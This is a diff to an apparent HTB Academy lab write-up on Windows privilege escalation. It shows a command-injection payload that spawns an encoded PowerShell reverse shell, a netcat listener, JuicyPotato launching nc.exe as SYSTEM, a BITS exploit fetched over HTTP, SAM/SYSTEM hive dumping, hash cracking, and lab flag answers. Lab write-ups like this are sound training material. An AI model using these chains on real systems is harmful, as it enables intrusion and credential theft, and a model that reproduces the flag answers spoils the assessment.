-### We will be prompted for confirmation, enter 'Y' for accept
-
 #### Technical Methodology & Exploit Execution:
 
 Set-ExecutionPolicy bypass -Scope process
@@ -2919,9 +2681,6 @@ Find-AllVulns
 ![Figure 97.3 — Lab execution and output verification (Page 97)](/assets/images/posts/htb-academy/windows-privilege-escalation/p097_03.png)
 *_Figure 97.3 — Lab execution and output verification (Page 97)_*
 
-
-
-### settings
 
 There are several possible vulnerabilities, which their 'VulnStatus' is stated as
 'Appear Vulnerable'.
@@ -2959,9 +2718,6 @@ exploit
 *_Figure 98.1 — Lab execution and output verification (Page 98)_*
 
 
-
-### Lets run the command on the target machine
-
 #### Technical Methodology & Exploit Execution:
 
 sessions -i 1
@@ -2982,9 +2738,6 @@ to get the current user:
 ![Figure 99.4 — Lab execution and output verification (Page 99)](/assets/images/posts/htb-academy/windows-privilege-escalation/p099_04.jpg)
 *_Figure 99.4 — Lab execution and output verification (Page 99)_*
 
-
-
-### First lets see our current process ID
 
 We are htb-student. We need to proceed to escalate our privileges, as planned
 above.
@@ -3012,9 +2765,6 @@ ps
 ![Figure 100.3 — Lab execution and output verification (Page 100)](/assets/images/posts/htb-academy/windows-privilege-escalation/p100_03.jpg)
 *_Figure 100.3 — Lab execution and output verification (Page 100)_*
 
-
-
-### to performs the process migration
 
 We will look on the processes whose Arch says x64 – in theory every process
 which runs on 64bits should be suffice, but there are variable and success does
@@ -3048,13 +2798,9 @@ exploit
 *_Figure 101.2 — Lab execution and output verification (Page 101)_*
 
 
-
-### Now as it is cmd terminal, we run the command
-
 #### Technical Methodology & Exploit Execution:
 
 type C:\Users\Administrator\Desktop\flag.txt
-
 
 
 *Note – there are probably more exploits out there found on 'Sherlock' tools
@@ -3071,7 +2817,6 @@ that are exploitable, but for this writeup one method is enough. *
 
 ![Figure 102.4 — Lab execution and output verification (Page 102)](/assets/images/posts/htb-academy/windows-privilege-escalation/p102_04.jpg)
 *_Figure 102.4 — Lab execution and output verification (Page 102)_*
-
 
 
 ### Windows Desktop Versions
@@ -3125,9 +2870,6 @@ Find-AllVulns
 *_Figure 104.2 — Lab execution and output verification (Page 104)_*
 
 
-
-### Lets use that, we run the commands
-
 #### Technical Methodology & Exploit Execution:
 
 type C:\Users\Administrator\Desktop\flag.txt
@@ -3145,7 +2887,6 @@ for easier coping the flag's content*
 
 ![Figure 105.3 — Lab execution and output verification (Page 105)](/assets/images/posts/htb-academy/windows-privilege-escalation/p105_03.png)
 *_Figure 105.3 — Lab execution and output verification (Page 105)_*
-
 
 
 ### Capstone: Skills Assessment
@@ -3177,9 +2918,6 @@ Lets open the browser and enter 'http://`<target-IP>`/':
 ![Figure 106.2 — Lab execution and output verification (Page 106)](/assets/images/posts/htb-academy/windows-privilege-escalation/p106_02.jpg)
 *_Figure 106.2 — Lab execution and output verification (Page 106)_*
 
-
-
-### Lets test it with a simple localhost '127.0.0.1'
 
 We get to this connection tester, where we are expected to enter IP
 Lets test it with a simple localhost '127.0.0.1':
@@ -3216,9 +2954,6 @@ command that we will run is:
 *_Figure 107.3 — Lab execution and output verification (Page 107)_*
 
 
-
-### brief /format:table' – here is a breakdown of the command
-
 ![Figure 108.1 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/windows-privilege-escalation/p108_01.png)
 *_Figure 108.1 — Lab execution and output verification (Page 108)_*
 
@@ -3228,9 +2963,6 @@ command that we will run is:
 ![Figure 108.3 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/windows-privilege-escalation/p108_03.png)
 *_Figure 108.3 — Lab execution and output verification (Page 108)_*
 
-
-
-### Here is more beautified format of the output
 
 Now, those hotfixes are referred by Microsoft as 'Knowledge Base' – or KB. And
 in our command we request the WMI for 'update codes' – about installed
@@ -3257,9 +2989,6 @@ provided in this output.
 ![Figure 109.3 — Lab execution and output verification (Page 109)](/assets/images/posts/htb-academy/windows-privilege-escalation/p109_03.png)
 *_Figure 109.3 — Lab execution and output verification (Page 109)_*
 
-
-
-### If you initiated a cmd reverse shell, please enter
 
 > **Lab Question (Page 110)**: Find the password for the ldapadmin account somewhere on the system.
 >
@@ -3291,9 +3020,6 @@ question before the second question), either way this is the search command:
 *_Figure 110.1 — Lab execution and output verification (Page 110)_*
 
 
-
-### 'Administrator' folder
-
 > **Lab Question (Page 111)**: Escalate privileges and submit the contents of the flag.txt file on the Administrator Desktop.
 >
 > **Flag / Answer**: `Ev3ry_sysadm1ns_n1ghtMare!`
@@ -3323,9 +3049,6 @@ port 4444:
 *_Figure 111.2 — Lab execution and output verification (Page 111)_*
 
 
-
-### Lets initiate reverse shell listener
-
 Lets initiate reverse shell listener:
 ```bash
 nc -lnvp 4444
@@ -3333,7 +3056,7 @@ nc -lnvp 4444
 
 
 And enter our reverse shell payload to the 'Connection Tester':
-127.0.0.1 -n 1 && powershell -e <base64 payload>
+127.0.0.1 -n 1 && powershell -e &lt;base64 payload>
 In the website there will be no visible output:
 
 But we will get a shell (powershell), let's check our user again:
@@ -3355,9 +3078,6 @@ Ok it is the ordinary user, time to elevate the privileges.
 ![Figure 112.5 — Lab execution and output verification (Page 112)](/assets/images/posts/htb-academy/windows-privilege-escalation/p112_05.jpg)
 *_Figure 112.5 — Lab execution and output verification (Page 112)_*
 
-
-
-### Lets run
 
 Lets run:
 ```bash
@@ -3387,9 +3107,6 @@ cd C:\Tools
 *_Figure 113.2 — Lab execution and output verification (Page 113)_*
 
 
-
-### shown many times, so I will only give here the commands
-
 #### Technical Methodology & Exploit Execution:
 
 c:\Tools\JuicyPotato.exe -l 53375 -p
@@ -3403,9 +3120,6 @@ c:\windows\system32\cmd.exe -a "/c c:\Tools\nc.exe
 ![Figure 114.2 — Lab execution and output verification (Page 114)](/assets/images/posts/htb-academy/windows-privilege-escalation/p114_02.jpg)
 *_Figure 114.2 — Lab execution and output verification (Page 114)_*
 
-
-
-### and we have a shell
 
 #### Technical Methodology & Exploit Execution:
 
@@ -3432,13 +3146,9 @@ c:\windows\system32\WindowsPowerShell\v1.0\powershell.exe -a
 *_Figure 115.4 — Lab execution and output verification (Page 115)_*
 
 
-
-### And we run
-
 Now our shell is powershell, we confirm with 'whomi' that we are 'SYSTEM',
 And we run:
 C:\Users\Administrator\Desktop\flag.txt
-
 
 
 Now, why the '{7A6D9C0A-1E7A-41B6-82B4-C3F7A27BA381}'? it is what is
@@ -3466,9 +3176,6 @@ work*
 ![Figure 116.2 — Lab execution and output verification (Page 116)](/assets/images/posts/htb-academy/windows-privilege-escalation/p116_02.png)
 *_Figure 116.2 — Lab execution and output verification (Page 116)_*
 
-
-
-### symbolic links of each other
 
 > **Lab Question (Page 117)**: After escalating privileges, locate a file named confidential.txt. Submit the contents of this file.
 >
@@ -3509,7 +3216,6 @@ with quotation marks. *
 *_Figure 117.3 — Lab execution and output verification (Page 117)_*
 
 
-
 ### Capstone: Skills Assessment
 
 > **Lab Question (Page 118)**: Find left behind cleartext credentials for the iamtheadministrator domain admin account.
@@ -3546,9 +3252,6 @@ and see what we have:
 *_Figure 118.2 — Lab execution and output verification (Page 118)_*
 
 
-
-### We can also run this script
-
 > **Lab Question (Page 119)**: Escalate privileges to SYSTEM and submit the contents of the flag.txt file on the Administrator Desktop
 >
 > **Flag / Answer**: `el3vatEd_1nstall$_v3ry_r1sky`
@@ -3566,9 +3269,6 @@ The build is 18363:
 ![Figure 119.2 — Lab execution and output verification (Page 119)](/assets/images/posts/htb-academy/windows-privilege-escalation/p119_02.jpg)
 *_Figure 119.2 — Lab execution and output verification (Page 119)_*
 
-
-
-### machine
 
 It is more advanced than what we had in prior sections, so whatever worked
 there might not work here.
@@ -3592,7 +3292,6 @@ cd C:\Tools
 ```
 
 
-
 when we created 'C:\Tools', and established our powershell there – lets get the
 executable:
 
@@ -3605,9 +3304,6 @@ executable:
 ![Figure 120.3 — Lab execution and output verification (Page 120)](/assets/images/posts/htb-academy/windows-privilege-escalation/p120_03.jpg)
 *_Figure 120.3 — Lab execution and output verification (Page 120)_*
 
-
-
-### confirm download on target's machine
 
 ```bash
 python -m http.server 8080
@@ -3624,7 +3320,6 @@ confirm download on target's machine:
 
 And we run the exploit:
 .\BitsArbitraryFileMoveExploit.exe
-
 
 
 When exploited – and system cmd will be launched, lets run 'whoami' to
@@ -3645,9 +3340,6 @@ type C:\Users\Administrator\Desktop\flag.txt
 ![Figure 121.4 — Lab execution and output verification (Page 121)](/assets/images/posts/htb-academy/windows-privilege-escalation/p121_04.jpg)
 *_Figure 121.4 — Lab execution and output verification (Page 121)_*
 
-
-
-### 'powershell'
 
 > **Lab Question (Page 122)**: There is 1 disabled local admin user on this system with a weak password that may be used to access other systems in the network and is worth reporting to the client. After escalating privileges retrieve the NTLM hash for this user and crack it offline. Submit the cleartext password for this account.
 >
@@ -3680,9 +3372,6 @@ are local admins:
 ![Figure 122.3 — Lab execution and output verification (Page 122)](/assets/images/posts/htb-academy/windows-privilege-escalation/p122_03.jpg)
 *_Figure 122.3 — Lab execution and output verification (Page 122)_*
 
-
-
-### system, and we will get the error
 
 The only disabled user who is a local admin is 'aksadmin' – that is our target.
 Ok now that we know our target user – we need to obtain the files: SAM,
@@ -3720,9 +3409,6 @@ net localgroup administrators htb-student /add
 *_Figure 123.3 — Lab execution and output verification (Page 123)_*
 
 
-
-### our user should be on the list
-
 Ok now when we run
 ```bash
 net localgroup Administrators
@@ -3750,15 +3436,9 @@ reg save HKLM\SYSTEM C:\Tools\SYSTEM
 *_Figure 124.3 — Lab execution and output verification (Page 124)_*
 
 
-
-### Lets check 'C:\Tools'
-
 ![Figure 125.1 — Lab execution and output verification (Page 125)](/assets/images/posts/htb-academy/windows-privilege-escalation/p125_01.jpg)
 *_Figure 125.1 — Lab execution and output verification (Page 125)_*
 
-
-
-### 'secretsdump' tool
 
 ```bash
 python server.py
@@ -3790,9 +3470,6 @@ echo 5835048ce94ad0564e29a924a03510ef > hash.txt
 ![Figure 126.3 — Lab execution and output verification (Page 126)](/assets/images/posts/htb-academy/windows-privilege-escalation/p126_03.png)
 *_Figure 126.3 — Lab execution and output verification (Page 126)_*
 
-
-
-### (-m 1000 is for NTLM hashes)
 
 #### Technical Methodology & Exploit Execution:
 
